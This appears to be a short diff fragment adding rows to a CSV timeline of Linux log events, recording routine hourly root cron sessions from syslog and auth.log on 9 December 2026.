+2026-12-09 04:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:74
+2026-12-09 04:00:02,session_closed,CRON session closed for root,var/log/auth.log:181
+2026-12-09 05:00:01,session_opened,CRON session opened for root(uid=0),var/log/auth.log:182
+2026-12-09 05:00:01,cron_run,cron ran for root: cd / && run-parts --report /etc/cron.hourly,var/log/syslog:75
+2026-12-09 05:00:02,session_closed,CRON session closed for root,var/log/auth.log:183
